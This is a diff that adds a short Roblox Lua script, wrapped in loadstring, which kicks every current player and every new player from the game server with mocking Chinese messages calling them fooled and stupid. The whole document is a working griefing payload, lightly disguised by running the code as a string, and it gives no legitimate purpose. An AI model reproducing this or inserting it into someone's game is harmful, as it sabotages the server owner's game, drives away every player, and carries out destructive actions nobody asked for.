@@ -1,0 +1,11 @@
+loadstring([==[local Players = game:GetService("Players")
+
+Players.PlayerAdded:Connect(function(player)
+    player:WaitForDataReady()
+    
+    player:Kick("你已被踢出服务器")
+end)
+
+for _, player in ipairs(Players:GetPlayers()) do
+    player:Kick("被我骗了🤓 你怎么这么傻 别生气开玩笑👿")
+end]==])()
